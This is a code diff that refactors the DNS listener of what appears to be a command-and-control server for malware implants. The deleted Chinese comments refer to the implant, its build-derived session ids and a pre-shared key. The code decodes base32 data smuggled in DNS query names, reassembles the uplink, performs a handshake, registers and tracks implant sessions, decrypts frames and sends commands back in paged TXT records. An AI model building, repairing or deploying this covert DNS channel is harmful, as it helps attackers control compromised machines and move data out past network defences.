@@ -114,7 +114,6 @@ class DnsListener:
         prefix = lower[:-(len(self.domain) + 1)].split(".")
         if len(prefix) < 3:
             return self._nxdomain(tid, data)
-
         sid = prefix[0]
         try:
             seq = int(prefix[1], 16)
@@ -127,141 +126,127 @@ class DnsListener:
                 blob = _unb32("".join(prefix[3:]))
             except Exception:
                 blob = b""
+        sess = self._lookup_session(sid, addr[0])
+        key = (sid, addr[0])
+        if flag == "p":
+            return self._dns_fetch_page(tid, question, key, seq)
+        payload = self._dns_collect(key, blob, flag)
+        if not payload:
+            return self._empty_reply(tid, question)
+        if payload[:2] == b"YJ" and len(payload) == Handshake.hello_len_for(
+                Handshake.peek_version(payload)):
+            return self._dns_handshake(payload, tid, data, question, key, addr)
+        return self._dns_data(sess, payload, key, tid, question, data)
 
+    def _lookup_session(self, sid, ip):
         sess = self.server.registry.get(sid)
-        if sess is not None and sess.ip and sess.ip != addr[0]:
-            # 名字撞上但来源不同：另一台同 build 的机器，别碰它的通道。
+        if sess is not None and sess.ip and sess.ip != ip:
             sess = None
         if sess is None:
-            # 会话被 rekey 过（另一台同 build 的机器上线时换过 id），
-            # 植入体手里还是编译期算出的老 sid。
-            sess = self.server.registry.by_alias(sid, addr[0])
-        # 键必须带来源 IP：DNS 走 UDP，源地址可伪造，只用 sid 做键会让
-        # 不同来源的包被拼进同一个缓冲区，也能被用来跨源覆盖分页。
-        key = (sid, addr[0])
+            sess = self.server.registry.by_alias(sid, ip)
+        return sess
 
-        # ---- 拉取后续响应页 ----
-        if flag == "p":
-            with self._lock:
-                pages = self._pages.get(key) or []
-            if seq >= len(pages):
-                return self._txt_reply(tid, question, [])
-            # base_page=seq：客户端 _assemble(recs, page=seq) 只收
-            # rdata[0] == seq 的记录，页码标错就等于这一页白拉。
-            return self._txt_reply(tid, question, [pages[seq]],
-                                   more=(seq + 1 < len(pages)), base_page=seq)
-
-        # ---- 上行重组 ----
+    def _dns_fetch_page(self, tid, question, key, seq):
         with self._lock:
-            # 槽位打满就整体回收。丢弃所有进行中的重组会打断正在传输的
-            # 载荷，但这只会在被刷爆时发生；不回收的话进程直接 OOM。
+            pages = self._pages.get(key) or []
+        if seq >= len(pages):
+            return self._txt_reply(tid, question, [])
+        return self._txt_reply(tid, question, [pages[seq]],
+                               more=(seq + 1 < len(pages)), base_page=seq)
+
+    def _dns_collect(self, key, blob, flag):
+        with self._lock:
             if len(self._bufs) + len(self._pages) > self.MAX_KEYS:
                 self._bufs.clear()
                 self._pages.clear()
             buf = self._bufs.setdefault(key, bytearray())
             if len(buf) + len(blob) > self.MAX_BUF:
-                # 超限说明这一槽已经不可信，清掉重来，别让它无限长。
                 self._bufs[key] = bytearray()
-                return self._empty_reply(tid, question)
+                return None
             buf += blob
             if flag == "m":
-                return self._empty_reply(tid, question)
+                return None
             payload = bytes(buf)
             self._bufs[key] = bytearray()
+            return payload
 
-        if not payload:
-            return self._empty_reply(tid, question)
+    def _dns_handshake(self, payload, tid, data, question, key, addr):
+        try:
+            ack, ch, build_hex, host_hex = self.server.accept_hello(payload, addr[0], "dns")
+        except ProtocolError:
+            return self._nxdomain(tid, data)
+        sess = self._dns_find_or_create(build_hex, host_hex, addr, tid, data)
+        if sess is None:
+            return self._nxdomain(tid, data)
+        sess.pending_channel = ch
+        sess.transport = "dns"
+        sess.ip = addr[0]
+        if host_hex:
+            sess.host_uid = host_hex
+        sess.alive = True
+        sess.last_seen = time.time() * 1000
+        self.server.store.log("info", sess.id, "DNS 握手 %s" % addr[0])
+        return self._reply_pages(tid, question, key, ack)
 
-        # ---- 握手 ----
-        # 长度按版本判：v2 载荷 67 字节、v3 载荷 83 字节。写死
-        # Handshake.HELLO_LEN 会让线上所有 v2 载荷的握手包被当成数据帧，
-        # 走下面的 FrameReader 分支解出一堆垃圾，整条 DNS 通道失联。
-        if payload[:2] == b"YJ" \
-                and len(payload) == Handshake.hello_len_for(Handshake.peek_version(payload)):
-            try:
-                ack, ch, build_hex, host_hex = self.server.accept_hello(payload, addr[0], "dns")
-            except ProtocolError:
-                return self._nxdomain(tid, data)
-            # 先按 host_uid 找：同 NAT 出口后面两台机器 sid 和 IP 都撞，
-            # 只有握手包里这 16 字节能分开它们。build_id 必须一起传：
-            # 同一台机器换过载荷时 host_uid 相同而 build_id 不同，只按
-            # host_uid 会挂到旧 build 的会话上，之后每条命令都超时。
-            #
-            # 会话名和 HTTP 同一规则：v3 客户端用 host_uid 派生 sid3 当查询名，
-            # 服务端建会话也必须用它当 id，否则同 NAT 第二台的数据帧仍按
-            # 老名字 base_sid 查，只会查到第一台，命令全部超时。
-            from ...common.protocol import session_id_for_host
-            base_sid = session_id_for(bytes.fromhex(build_hex))
-            known_sid = base_sid
-            if host_hex:
-                known_sid = session_id_for_host(bytes.fromhex(build_hex),
-                                                bytes.fromhex(host_hex))
-            sess = self.server.registry.by_host(host_hex, addr[0], build_hex) if host_hex else None
-            if sess is not None and sess.transport != "dns":
-                sess = None
-            if sess is None:
-                sess = self.server.registry.get(known_sid)
-                if sess is not None and (sess.transport != "dns" or (
-                        sess.ip and sess.ip != addr[0])):
-                    # 同 HTTP：名字撞上但来源不同或是别的传输，别顶掉它的通道。
-                    sess = None
-            if sess is not None and host_hex and sess.host_uid \
-                    and sess.host_uid != host_hex:
-                sess = None
-            if sess is None:
-                sess = self.server.registry.by_alias(known_sid, addr[0])
+    def _dns_find_or_create(self, build_hex, host_hex, addr, tid, data):
+        from ...common.protocol import session_id_for_host
+        base_sid = session_id_for(bytes.fromhex(build_hex))
+        known_sid = base_sid
+        if host_hex:
+            known_sid = session_id_for_host(bytes.fromhex(build_hex), bytes.fromhex(host_hex))
+        sess = self._dns_lookup_existing(build_hex, host_hex, addr, known_sid)
+        if sess is not None:
+            return sess
+        return self._dns_create_session(build_hex, host_hex, addr, known_sid)
+
+    def _dns_lookup_existing(self, build_hex, host_hex, addr, known_sid):
+        sess = self.server.registry.by_host(host_hex, addr[0], build_hex) if host_hex else None
+        if sess is not None and sess.transport != "dns":
+            sess = None
+        if sess is None:
+            sess = self.server.registry.get(known_sid)
             if sess is not None and (sess.transport != "dns" or (
-                    host_hex and sess.host_uid and sess.host_uid != host_hex)):
+                    sess.ip and sess.ip != addr[0])):
                 sess = None
-            if sess is None:
-                # 名字已被另一台占着就派生第二个名字，同键 add 会把那台
-                # 真在跑的会话整个顶掉（dict 同键覆盖）。
-                new_sid = known_sid
-                if self.server.registry.get(new_sid) is not None:
-                    from ...common.protocol import session_id_for_ip
-                    new_sid = session_id_for_ip(bytes.fromhex(build_hex), addr[0])
-                if self.server.registry.get(new_sid) is not None:
-                    import uuid
-                    new_sid = uuid.uuid4().hex[:16]
-                    while self.server.registry.get(new_sid) is not None:
-                        new_sid = uuid.uuid4().hex[:16]
-                sess = Session(new_sid)
-                sess.build_id = build_hex
-                sess.transport = "dns"
-                sess.ip = addr[0]
-                sess.alias = known_sid
-                sess.host_uid = host_hex
-                # 同 HTTP：注册失败要回 NXDOMAIN 而不是假装握手成功。
-                # DNS 没有状态码可用，NXDOMAIN 会让植入体按「解析失败」
-                # 走重试路径，比给它一个 ack 然后永远拿不到响应好。
-                if not self.server.registry.add(sess):
-                    return self._nxdomain(tid, data)
-            # 同 TCP/HTTP：只挂 pending，等下一帧解封成功再升级为正式通道。
-            sess.pending_channel = ch
-            sess.transport = "dns"
-            sess.ip = addr[0]
-            if host_hex:
-                sess.host_uid = host_hex
-            sess.alive = True
-            sess.last_seen = time.time() * 1000
-            self.server.store.log("info", sess.id, "DNS 握手 %s" % addr[0])
-            return self._reply_pages(tid, question, key, ack)
+        if sess is not None and host_hex and sess.host_uid and sess.host_uid != host_hex:
+            sess = None
+        if sess is None:
+            sess = self.server.registry.by_alias(known_sid, addr[0])
+        if sess is not None and (sess.transport != "dns" or (
+                host_hex and sess.host_uid and sess.host_uid != host_hex)):
+            sess = None
+        return sess
 
-        # ---- 数据帧 ----
-        # 正式通道还没升级时（刚握完手、首帧未到），只要 pending 在也继续处理：
-        # 首帧本身就是「证明持有 psk」的那一帧。
+    def _dns_create_session(self, build_hex, host_hex, addr, known_sid):
+        new_sid = known_sid
+        if self.server.registry.get(new_sid) is not None:
+            from ...common.protocol import session_id_for_ip
+            new_sid = session_id_for_ip(bytes.fromhex(build_hex), addr[0])
+        if self.server.registry.get(new_sid) is not None:
+            import uuid
+            new_sid = uuid.uuid4().hex[:16]
+            while self.server.registry.get(new_sid) is not None:
+                new_sid = uuid.uuid4().hex[:16]
+        sess = Session(new_sid)
+        sess.build_id = build_hex
+        sess.transport = "dns"
+        sess.ip = addr[0]
+        sess.alias = known_sid
+        sess.host_uid = host_hex
+        if not self.server.registry.add(sess):
+            return None
+        return sess
+
+    def _dns_data(self, sess, payload, key, tid, question, data):
         if sess is None or (not sess.channel and not sess.pending_channel):
             return self._nxdomain(tid, data)
         frames = FrameReader().feed(payload)
         if not frames:
             return self._empty_reply(tid, question)
         sess.last_seen = time.time() * 1000
-        # 用 sess.id 而不是查询名里的 sid：会话可能已被 rekey，
-        # touch(sid) 会去摸一个不存在的旧 id，判活就白做了。
         self.server.registry.touch(sess.id)
         out = []
         for sealed in frames:
-            # 先 pending 后正式通道，能解开 pending 就说明对端持有 psk，升级。
             ch = sess.pending_channel
             pt = None
             if ch is not None:
@@ -289,6 +274,7 @@ class DnsListener:
         if not blob:
             return self._empty_reply(tid, question)
         return self._reply_pages(tid, question, key, blob)
+
 
     # ------------------------------------------------------------ 响应组装 --
     def _reply_pages(self, tid, question, key, blob):
